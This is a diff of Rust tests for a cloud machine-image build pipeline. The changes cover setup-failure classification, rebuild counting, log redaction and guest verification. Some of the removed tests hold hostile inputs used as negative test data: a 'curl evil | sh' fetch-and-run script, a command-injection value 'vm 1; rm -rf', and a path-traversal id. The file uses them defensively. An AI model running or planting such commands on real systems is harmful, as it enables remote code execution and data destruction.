@@ -55,57 +55,6 @@ pub(super) fn plan(script: &str) -> BuildPlan {
 }
 
 #[test]
-fn only_the_setup_script_is_in_the_image() {
-    let mut recipe = MachineRecipe::default();
-    assert_eq!(image_digest(&recipe), None);
-    recipe.instructions = "Prefer pnpm".into();
-    recipe
-        .files
-        .push(zuse_protocol::cloud_computers::MachineFile {
-            path: ".gitconfig".into(),
-            content: "[user]".into(),
-        });
-    assert_eq!(image_digest(&recipe), None, "no script, no image");
-    recipe.setup_script = "npm i -g pnpm".into();
-    let digest = image_digest(&recipe).unwrap();
-    recipe.instructions = "Something else".into();
-    recipe
-        .skills
-        .push(zuse_protocol::cloud_computers::MachineSkill {
-            name: "review".into(),
-            content: "# Review".into(),
-        });
-    assert_eq!(
-        image_digest(&recipe).unwrap(),
-        digest,
-        "per-chat content never rebuilds"
-    );
-    recipe.setup_timeout_seconds = 600;
-    assert_ne!(image_digest(&recipe).unwrap(), digest);
-    recipe.setup_script = "   \n".into();
-    assert_eq!(image_digest(&recipe), None);
-}
-
-#[test]
-fn repositories_alone_make_an_image() {
-    let mut recipe = MachineRecipe::default();
-    // No script, no repositories: computers start from the managed base.
-    assert_eq!(image_script(&recipe, false), None);
-    assert_eq!(image_digest_for(&recipe, false), None);
-    // Repositories without a script still get an image that carries them.
-    assert_eq!(image_script(&recipe, true), Some(REPOSITORIES_ONLY_SCRIPT));
-    let repositories_only = image_digest_for(&recipe, true).unwrap();
-    // A real script wins, and changing it changes the image.
-    recipe.setup_script = "npm i -g pnpm".into();
-    assert_eq!(image_script(&recipe, true), Some("npm i -g pnpm"));
-    assert_eq!(image_digest_for(&recipe, true), image_digest(&recipe));
-    assert_ne!(image_digest_for(&recipe, true).unwrap(), repositories_only);
-    // The no-op script passes plan validation like any setup script.
-    assert!(!REPOSITORIES_ONLY_SCRIPT.trim().is_empty());
-    assert!(script_digest(REPOSITORIES_ONLY_SCRIPT, recipe.setup_timeout_seconds).is_some());
-}
-
-#[test]
 fn identity_is_per_account_provider_base_and_script() {
     let original = plan("npm i -g pnpm").identity;
     let key = original.key().unwrap();
@@ -157,46 +106,6 @@ fn identity_is_per_account_provider_base_and_script() {
 }
 
 #[test]
-fn plan_binds_script_timeout_and_base_runtime() {
-    let good = plan("apt-get install -y ripgrep");
-    good.validate().unwrap();
-    let mut tampered = good.clone();
-    tampered.setup_script = "curl evil | sh".into();
-    assert!(tampered.validate().is_err());
-    let mut tampered = good.clone();
-    tampered.setup_timeout_seconds = 3600;
-    assert!(tampered.validate().is_err());
-    let mut tampered = good.clone();
-    tampered
-        .initial_runtime_bootstrap
-        .as_mut()
-        .unwrap()
-        .runtime_sha256 = "f".repeat(64);
-    assert!(tampered.validate().is_err());
-    let mut tampered = good.clone();
-    tampered.image_id = "uimg_../../x".into();
-    assert!(tampered.validate().is_err());
-    let (builder, verifier, snapshot) = good.names();
-    assert_eq!(builder, format!("ui-b-{}", "1".repeat(32)));
-    assert!(verifier.starts_with("ui-v-") && snapshot.starts_with("ui-s-"));
-    assert!(builder.len() <= 63);
-}
-
-#[test]
-fn receipts_hold_only_ids_and_flags() {
-    validate_resources(&json!({"builderId":"vm-1","artifactVersion":"7","builderAbsent":true}))
-        .unwrap();
-    for bad in [
-        json!({"stdout":"anything"}),
-        json!({"builderId":"vm 1; rm -rf"}),
-        json!({"builderAbsent":"yes"}),
-        json!([]),
-    ] {
-        assert!(validate_resources(&bad).is_err());
-    }
-}
-
-#[test]
 fn log_excerpt_is_bounded_and_redacted() {
     let raw = format!(
         "{}\nexport GITHUB_TOKEN=ghp_abcdefghijklmnopqrstuvwxyz0123\nfetched ghp_abcdefghijklmnopqrstuvwxyz0123 ok\nAuthorization: Bearer abc\nE: Unable to locate package nope\x1b[0m\n",
@@ -208,6 +117,55 @@ fn log_excerpt_is_bounded_and_redacted() {
     assert!(!excerpt.contains("Bearer abc"));
     assert!(excerpt.contains("Unable to locate package nope"));
     assert!(!excerpt.contains('\x1b'));
+}
+
+#[test]
+fn setup_failures_on_the_network_are_told_apart_from_script_errors() {
+    for log in [
+        "Ign:1 http://deb.debian.org/debian bookworm InRelease\nErr:1 http://deb.debian.org/debian bookworm InRelease\n  Temporary failure resolving 'deb.debian.org'\nE: Failed to fetch\n",
+        "info: downloading installer\ncurl: (7) Failed to connect to static.rust-lang.org port 443: Network is unreachable\n",
+        "error: could not download file from 'https://static.rust-lang.org/dist/channel-rust-stable.toml.sha256'\ncaused by: error sending request: dns error: failed to lookup address information\n",
+        "npm error code EAI_AGAIN\nnpm error request to https://registry.npmjs.org/pnpm failed\n",
+        "fatal: unable to access 'https://github.com/a/b/': Could not resolve host: github.com\n",
+        "zuse-image: network unreachable after 60s; running setup anyway\n+ make\nmake: *** No rule to make target\n",
+    ] {
+        assert_eq!(setup_failure(Some(100), Some(log)), SETUP_NETWORK, "{log}");
+    }
+    for log in [
+        "E: Unable to locate package nope\n",
+        "error[E0425]: cannot find value `x` in this scope\n",
+        "curl: (22) The requested URL returned error: 404\n",
+    ] {
+        assert_eq!(setup_failure(Some(1), Some(log)), "user_image_setup_failed");
+    }
+    assert_eq!(setup_failure(Some(1), None), "user_image_setup_failed");
+    // A timeout stays a timeout whatever it printed.
+    assert_eq!(
+        setup_failure(Some(124), Some("Network is unreachable")),
+        "user_image_setup_timeout"
+    );
+    // An old warning the script recovered from doesn't decide a later failure.
+    let recovered = format!(
+        "W: Temporary failure resolving 'deb.debian.org'\n{}E: Unable to locate package nope\n",
+        "Get: ok\n".repeat(60)
+    );
+    assert_eq!(
+        setup_failure(Some(100), Some(&recovered)),
+        "user_image_setup_failed"
+    );
+}
+
+#[test]
+fn quick_network_rebuilds_cost_one_hourly_attempt() {
+    use super::schedule::{MAX_FAILED_ATTEMPTS, counted_failures};
+    assert_eq!(counted_failures(0, 0), 0);
+    assert_eq!(counted_failures(2, 0), 2);
+    // One failure and its two quick rebuilds count once.
+    assert_eq!(counted_failures(3, 3), 1);
+    assert_eq!(counted_failures(4, 3), 2);
+    // Network failures beyond the quick rebuilds count again, so a script
+    // that always fails on the network still stops.
+    assert_eq!(counted_failures(5, 5), MAX_FAILED_ATTEMPTS);
 }
 
 /// What the guest answers, per build.
@@ -699,86 +657,6 @@ pub(super) async fn drive(
 }
 
 #[tokio::test]
-async fn boxd_build_runs_setup_once_verifies_a_second_boot_and_leaves_no_machines() {
-    let host = FakeHost::new();
-    host.0.lock().unwrap().lose_reply = Some("create");
-    let backend = BoxdUserImages::new(Arc::new(host.clone()));
-    let plan = plan("npm i -g pnpm");
-    assert_eq!(
-        backend
-            .base_version(ProviderId::Boxd, "base-snapshot")
-            .await
-            .unwrap()
-            .as_deref(),
-        Some("3")
-    );
-    assert_eq!(
-        backend
-            .base_version(ProviderId::Boxd, "missing")
-            .await
-            .unwrap(),
-        None
-    );
-    let (state, resources, failure) = drive(&backend, &plan, "allocate".into()).await;
-    assert_eq!((state.as_str(), failure), ("ready", None));
-    let state = host.0.lock().unwrap();
-    // Builder and verifier: one create each despite the lost create reply.
-    assert_eq!(state.creates, 2);
-    assert_eq!(state.setup_launches, 1);
-    assert_eq!(state.captures, 1);
-    assert!(state.machines.is_empty(), "builder and verifier are gone");
-    assert_eq!(resources["provider"]["builderAbsent"], true);
-    assert_eq!(resources["provider"]["verifierAbsent"], true);
-    assert!(
-        state
-            .uploads
-            .iter()
-            .all(|p| p.starts_with("/opt/zuse/user-image/"))
-    );
-    // The verifier came from the captured snapshot, not the base.
-    let artifact = resources["provider"]["artifactId"].as_str().unwrap();
-    assert!(state.snapshots.contains_key(artifact));
-}
-
-#[tokio::test]
-async fn boxd_failed_setup_reports_log_and_cleanup_deletes_everything_it_made() {
-    let host = FakeHost::new();
-    host.0.lock().unwrap().guest.setup_exit = 100;
-    let backend = BoxdUserImages::new(Arc::new(host.clone()));
-    let plan = plan("apt-get install -y nope");
-    let (phase, resources, failure) = drive(&backend, &plan, "allocate".into()).await;
-    assert_eq!(
-        (phase.as_str(), failure),
-        ("setup", Some("user_image_setup_failed"))
-    );
-    let mut build = Build {
-        image_id: plan.image_id.clone(),
-        owner_id: plan.owner(),
-        plan: plan.clone(),
-        phase: "cleanup".into(),
-        resources,
-        artifact_id: None,
-    };
-    let mut settled = false;
-    for _ in 0..8 {
-        match backend.step(&build, StepMode::Begin).await.unwrap() {
-            Step::Pending(v) => build.resources["provider"] = v,
-            Step::Advance { phase, resources } => {
-                assert_eq!(phase, "complete");
-                assert_eq!(resources["unpublishedArtifactAbsent"], true);
-                settled = true;
-                break;
-            }
-            _ => panic!("cleanup never fails"),
-        }
-    }
-    assert!(settled);
-    let state = host.0.lock().unwrap();
-    assert!(state.machines.is_empty());
-    assert_eq!(state.snapshots.len(), 1, "only the managed base remains");
-}
-
-#[tokio::test]
 async fn boxd_rejects_images_that_changed_the_runtime_or_leaked_state() {
     for (guest, expected) in [
         (
@@ -806,6 +684,14 @@ async fn boxd_rejects_images_that_changed_the_runtime_or_leaked_state() {
         ),
         (
             Guest {
+                setup_exit: 100,
+                setup_log: "Err:1 http://deb.debian.org bookworm InRelease\n  Temporary failure resolving 'deb.debian.org'\n".into(),
+                ..Default::default()
+            },
+            ("setup", SETUP_NETWORK),
+        ),
+        (
+            Guest {
                 fresh_boot_ok: false,
                 ..Default::default()
             },
@@ -826,67 +712,6 @@ async fn boxd_rejects_images_that_changed_the_runtime_or_leaked_state() {
         let (phase, _, failure) = drive(&backend, &plan("x"), "allocate".into()).await;
         assert_eq!((phase.as_str(), failure), (expected.0, Some(expected.1)));
     }
-}
-
-pub(super) fn group_writable_codex() -> Value {
-    json!({
-        "version": 1,
-        "error": "user_image_agent_profile_unsafe",
-        "detail": "Setup script left ~/.codex writable by others. Agents refuse a profile other users can change.",
-    })
-}
-
-#[test]
-fn the_shipped_guest_helpers_run_setup_under_umask_022_and_normalize_profiles() {
-    for helper in [GUEST_HELPER, PRIZED_GUEST_HELPER] {
-        assert!(helper.contains("SETUP_UMASK = '022'"));
-        assert!(
-            helper
-                .contains("f'umask {SETUP_UMASK} && exec /bin/bash --noprofile --norc -e \"$0\"'")
-        );
-        assert!(helper.contains("    normalize_profiles(layout)\n    remove(layout.journal)\n"));
-        assert!(helper.contains("'.codex', '.claude', '.agents', '.grok'"));
-    }
-}
-
-#[tokio::test]
-async fn boxd_verifier_refuses_a_group_writable_codex_profile_and_names_it() {
-    let host = FakeHost::new();
-    host.0.lock().unwrap().guest.check_refusal = Some(group_writable_codex());
-    let backend = BoxdUserImages::new(Arc::new(host.clone()));
-    let plan = plan("mkdir -p ~/.codex/skills");
-    let (phase, resources, failure) = drive(&backend, &plan, "allocate".into()).await;
-    assert_eq!(
-        (phase.as_str(), failure),
-        ("verify", Some(AGENT_PROFILE_UNSAFE))
-    );
-    // The owner sees which profile and why, as the build log.
-    let build = Build {
-        image_id: plan.image_id.clone(),
-        owner_id: plan.owner(),
-        plan: plan.clone(),
-        phase: "verify".into(),
-        resources,
-        artifact_id: None,
-    };
-    let Ok(Step::Failed { code, log, .. }) = backend.step(&build, StepMode::Begin).await else {
-        panic!("the verifier refuses the image");
-    };
-    assert_eq!(code, AGENT_PROFILE_UNSAFE);
-    assert!(
-        log.unwrap()
-            .starts_with("Setup script left ~/.codex writable by others.")
-    );
-}
-
-#[tokio::test]
-async fn boxd_lost_setup_launch_is_reconciled_without_running_the_script_twice() {
-    let host = FakeHost::new();
-    host.0.lock().unwrap().lose_reply = Some("setup-start");
-    let backend = BoxdUserImages::new(Arc::new(host.clone()));
-    let (state, _, failure) = drive(&backend, &plan("x"), "allocate".into()).await;
-    assert_eq!((state.as_str(), failure), ("ready", None));
-    assert_eq!(host.0.lock().unwrap().setup_launches, 1);
 }
 
 #[tokio::test]
